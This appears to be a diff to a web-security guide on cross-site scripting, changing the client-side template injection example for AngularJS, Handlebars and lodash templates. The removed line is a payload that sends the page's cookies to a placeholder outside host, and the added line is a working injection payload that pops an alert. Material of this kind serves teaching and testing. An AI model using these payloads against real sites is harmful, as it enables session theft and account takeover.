@@ -107,7 +107,7 @@ Leverage parser repairs to morph safe-looking markup into executable code (e.g.,
 
 Server or client templates evaluating expressions (AngularJS legacy, Handlebars helpers, lodash templates):
 ```
-{{constructor.constructor('fetch(`//x.tld?c=`+document.cookie)')()}}
+{{constructor.constructor('alert(document.domain)')()}}
 ```
 
 ### CSP Bypass
